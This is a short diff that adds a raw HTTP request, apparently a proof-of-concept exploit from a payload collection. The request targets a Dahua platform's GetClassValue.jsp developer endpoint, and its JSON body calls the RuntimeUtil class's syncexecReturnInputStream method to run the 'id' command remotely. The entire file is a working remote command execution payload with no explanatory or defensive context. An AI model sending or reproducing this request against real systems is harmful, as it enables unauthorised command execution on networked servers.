@@ -1,0 +1,12 @@
+POST /evo-apigw/admin/API/Developer/GetClassValue.jsp HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0
+Content-Type: application/json
+ 
+{
+    "data": {
+        "clazzName": "com.dahua.admin.util.RuntimeUtil",
+        "methodName": "syncexecReturnInputStream",
+        "fieldName": ["id"]
+    }
+}
